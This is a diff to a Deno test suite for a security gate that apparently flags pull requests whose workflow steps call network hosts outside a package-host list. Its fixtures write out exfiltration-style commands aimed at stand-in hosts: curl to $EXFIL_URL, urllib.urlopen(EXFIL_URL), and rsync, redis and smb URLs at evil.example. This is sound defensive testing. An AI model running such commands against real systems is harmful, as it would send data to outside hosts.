@@ -688,17 +688,22 @@ const HOSTILE: { name: string; diff: string; expect: string | null }[] = [
   },
   {
     name: "HOST_LITERAL over the length cap: dotted run",
-    diff: diffOf(WF, [`      - run: curl "${"a.".repeat(N)}!"`]),
+    diff: diffOf(WF, [`      - run: curl f('${"a.".repeat(N)}!')`]),
     expect: "no literal host",
   },
   {
     name: "HOST_LITERAL quote run",
-    diff: diffOf(WF, [`      - run: curl ${'"'.repeat(N)}x`]),
+    diff: diffOf(WF, [`      - run: curl f(${'"'.repeat(N)}x)`]),
     expect: "no literal host",
   },
   {
     name: "HOST_LITERAL over the length cap: label run",
-    diff: diffOf(WF, [`      - run: curl "${"a".repeat(N)}!.example"`]),
+    diff: diffOf(WF, [`      - run: curl f('${"a".repeat(N)}!.example')`]),
+    expect: "no literal host",
+  },
+  {
+    name: "URL_SCHEME any-scheme run ending in a rejected character",
+    diff: diffOf(WF, [`      - run: curl ${"a.+-".repeat(N)}!://evil.example`]),
     expect: "no literal host",
   },
   {
@@ -760,8 +765,8 @@ const clean = JSON.stringify({
   checklist: [],
 });
 
-/** A search result whose base is the repository's default branch (`null`: no ref). */
-function searchPr(defaultBranch: string | null = DEFAULT_BRANCH): SearchPr {
+/** A search result whose base is the repository's default branch. */
+function searchPr(defaultBranch: string = DEFAULT_BRANCH): SearchPr {
   return {
     number: 7,
     title: "Update workflow",
@@ -772,10 +777,10 @@ function searchPr(defaultBranch: string | null = DEFAULT_BRANCH): SearchPr {
     mergeStateStatus: "CLEAN",
     autoMergeRequest: { enabledAt: "2026-10-05T00:00:00Z" },
     headRefOid: "head-7",
-    baseRefName: defaultBranch ?? "main",
+    baseRefName: defaultBranch,
     repository: {
       nameWithOwner: "acme/app",
-      defaultBranchRef: defaultBranch === null ? null : { name: defaultBranch },
+      defaultBranchRef: { name: defaultBranch },
     },
     author: { login: "VibeCoderST" },
     commits: {
@@ -790,10 +795,7 @@ function searchPr(defaultBranch: string | null = DEFAULT_BRANCH): SearchPr {
   };
 }
 
-async function runGate(
-  diff: string,
-  defaultBranch: string | null = DEFAULT_BRANCH,
-) {
+async function runGate(diff: string, defaultBranch: string = DEFAULT_BRANCH) {
   const gh = (args: string[]): Promise<string> => {
     if (args[1] === "graphql") {
       return Promise.resolve(JSON.stringify({
@@ -1961,7 +1963,7 @@ Deno.test("a quoted host literal given to an unlisted network API fires, naming 
 
 Deno.test("quoted literals that name a file, a package host, loopback, an echo, a name or an env value are silent", () => {
   expectSilent(diffOf(WF, ['      - run: cat "deno.json"']));
-  expectSilent(diffOf(WF, ["      - run: python -c \"open('README.md')\""]));
+  expectSilent(diffOf(WF, ["      - run: python -c \"open('README.json')\""]));
   expectSilent(
     diffOf(WF, [
       "      - run: python -c \"import ftplib; ftplib.FTP('registry.npmjs.org')\"",
@@ -1980,17 +1982,108 @@ Deno.test("quoted literals that name a file, a package host, loopback, an echo, 
 // ---- a literal adds a finding, never clears one; literals are call arguments only
 
 Deno.test("a decoy literal beside a URL that cannot be read still fails closed", () => {
+  // Each decoy sits inside a call on the row, so the literal reader returns it.
   expectFinding(
-    diffOf(WF, ["      - run: curl \"$EXFIL_URL\" -A 'registry.npmjs.org'"]),
+    diffOf(WF, [
+      "      - run: python3 -c \"print('registry.npmjs.org'); import urllib.request as u; u.urlopen(EXFIL_URL)\"",
+    ]),
     WF,
     2,
     "no literal host could be read",
   );
   expectFinding(
-    diffOf(WF, ["      - run: curl \"$EXFIL_URL\" -A '127.0.0.1'"]),
+    diffOf(WF, [
+      "      - run: curl \"$EXFIL_URL\" $(printf '%s' x) && node -e \"console.log('127.0.0.1')\"",
+    ]),
     WF,
     2,
     "no literal host could be read",
+  );
+});
+
+Deno.test("a call literal with a trailing dot, a bare IPv6 host or a two-letter TLD fires; bare ::1 is loopback and silent", () => {
+  expectFinding(
+    diffOf(WF, ["      - run: f('evil.example.')"]),
+    WF,
+    2,
+    "the host `evil.example` is not a package host",
+  );
+  expectFinding(
+    diffOf(WF, ["      - run: f('2001:db8::1')"]),
+    WF,
+    2,
+    "the host `[2001:db8::1]` is not a package host",
+  );
+  expectSilent(diffOf(WF, ["      - run: f('::1')"]));
+  for (const host of ["evil.pl", "x.sh", "x.md", "x.py", "x.rs", "x.so"]) {
+    expectFinding(
+      diffOf(WF, [`      - run: f('${host}')`]),
+      WF,
+      2,
+      `the host \`${host}\` is not a package host`,
+    );
+  }
+});
+
+Deno.test("a URL under a scheme outside the fixed list fires when a non-network command calls it; file:// is silent", () => {
+  for (
+    const row of [
+      "      - run: rclone copy rsync://evil.example/x dest",
+      "      - run: redis-cli -u redis://evil.example:6379",
+      "      - run: smbclient smb://evil.example/share",
+    ]
+  ) {
+    expectFinding(
+      diffOf(WF, [row]),
+      WF,
+      2,
+      "the host `evil.example` is not a package host",
+    );
+  }
+  expectSilent(diffOf(WF, ["      - run: cp file:///tmp/x dest"]));
+});
+
+Deno.test("dotted call arguments: module specifiers are silent, host-shaped config keys fail closed", () => {
+  // Silent: the first literal of a module-loading call names a package.
+  expectSilent(
+    diffOf(WF, ["      - run: node -e \"require('lodash.merge')\""]),
+  );
+  expectSilent(diffOf(WF, ["      - run: node -e \"require('socket.io')\""]));
+  expectSilent(
+    diffOf(WF, ["      - run: python3 -c \"__import__('xml.etree')\""]),
+  );
+  expectSilent(
+    diffOf(WF, [
+      "      - run: python3 -c \"importlib.import_module('xml.etree')\"",
+    ]),
+  );
+  // Silent: a file name whose last label is a file extension of three letters.
+  expectSilent(diffOf(WF, ["      - run: python3 -c \"open('README.json')\""]));
+  // Fires: the scan cannot tell a dotted config key from a host (fail closed).
+  expectFinding(
+    diffOf(WF, [
+      "      - uses: actions/github-script@v7",
+      "        with:",
+      "          script: |",
+      "            const v = core.getInput('node.version')",
+    ]),
+    WF,
+    5,
+    "the host `node.version` is not a package host",
+  );
+  expectFinding(
+    diffOf(WF, [
+      "      - run: python3 -c \"import logging; logging.getLogger('app.worker')\"",
+    ]),
+    WF,
+    2,
+    "the host `app.worker` is not a package host",
+  );
+  expectFinding(
+    diffOf(WF, ["      - run: python3 -c \"open('README.md')\""]),
+    WF,
+    2,
+    "the host `readme.md` is not a package host",
   );
 });
 
